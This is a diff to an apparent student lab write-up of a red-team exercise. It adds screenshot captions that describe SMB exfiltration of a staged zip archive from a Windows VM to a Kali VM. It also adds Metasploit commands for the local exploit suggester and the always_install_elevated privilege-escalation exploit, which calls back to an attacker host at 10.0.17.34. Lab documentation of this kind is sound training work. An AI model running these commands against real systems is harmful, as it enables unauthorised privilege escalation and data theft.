@@ -209,6 +209,7 @@ powershell -Command "Compress-Archive -Path C:\temp\*.txt -Destination Path C:\t
 
 <img width="1186" height="481" alt="image" src="https://github.com/user-attachments/assets/4ffb1bb2-0121-45b1-a373-b5efd5549fdc" />
 
+This screenshot, (although not requested,) shows the use of the download command to download the firstcampaign.zip file. This does use Http/Https, however this was done for testing purposes. 
 
 <h1> Phase 3: Non-Standard Data Exfiltration </h1>
 <h3> Objective: Exfil the consolidated log file using a protocol other than HTTP/HTTPS to evade standard network monitoring. Note, other than HTTPS doesn’t mean you can’t use OpenSSL/TLS.
@@ -216,9 +217,21 @@ powershell -Command "Compress-Archive -Path C:\temp\*.txt -Destination Path C:\t
 
 <h1> Phase 3: Documentation </h1>
 <img width="1107" height="650" alt="image" src="https://github.com/user-attachments/assets/8c5cae7e-9cd1-42a0-8326-8852fd6f15f0" />
+
+This screenshot shows the SMB server being setup to use the champuser account using a password which has been blocked out. 
+
 <img width="918" height="615" alt="image" src="https://github.com/user-attachments/assets/a145cf72-552b-479e-a2f4-3601f8976e2a" />
+
+This screenshot shows the previously staged "firstcampaign.zip" file being copied from the Windows VM to the chosen destination on the Kali VM. this process uses SMB. Additionally, the blocked off section needed the champuser account passwords, which is reason for the red rectangles. 
+
 <img width="1344" height="823" alt="image" src="https://github.com/user-attachments/assets/04c02c7b-986e-4d86-8fa3-64a163c60189" />
+
+This screenshot shows the "firstcampaign.zip" file present on the Kali Linux VM after the use of SMB. This screenshot additionally shows the "firstcampaign.zip" being unzipped. 
+
 <img width="1288" height="483" alt="image" src="https://github.com/user-attachments/assets/726ee99b-1cf6-4b4d-8a77-3d20e51c00f8" />
+
+This screenshot shows the unzipped "firstcampaign.zip"'s contents and the file "01-whoami.txt" is used to show the "firstcampaign.zip"'s contents are legible. 
+
 
 <h1> Phase 4:  Local Privilege Escalation (LPE) </h1>
 <h3> Objective: Identify a local vulnerability, exploit it to gain SYSTEM privileges, and verify access from the attacker's machine. </h3>
@@ -226,7 +239,32 @@ powershell -Command "Compress-Archive -Path C:\temp\*.txt -Destination Path C:\t
 <h1> Phase 4: Documentation </h1>
 <img width="1571" height="939" alt="image" src="https://github.com/user-attachments/assets/efdba3c8-e9c8-4b03-b73f-d33f677604b4" />
 
+This screenshot shows the Metasploit exploit suggester being ran, as well as the chosen exploit that is targetable according to Metasploit. The command used to run the Metasploit exploit suggester is listed below:
+
+```shell
+
+run post/multi/recon/local_exploit_suggester
+
+```
+
 <img width="1197" height="700" alt="image" src="https://github.com/user-attachments/assets/13ca80dc-3770-4067-b2a0-c88292bc071d" />
+
+This screenshot shows the "always_install_elevated" vulnerability being exploited through the use of the command as shown below:
+
+```shell
+
+use exploit/windows/local/always_install_elevated
+
+set session 1
+
+set LHOST 10.0.17.34
+
+set LPORT 12003
+
+run
+
+```
+
 
 <img width="898" height="496" alt="image" src="https://github.com/user-attachments/assets/f8d55927-e2d5-4328-aff7-47f81e20f1aa" />
 
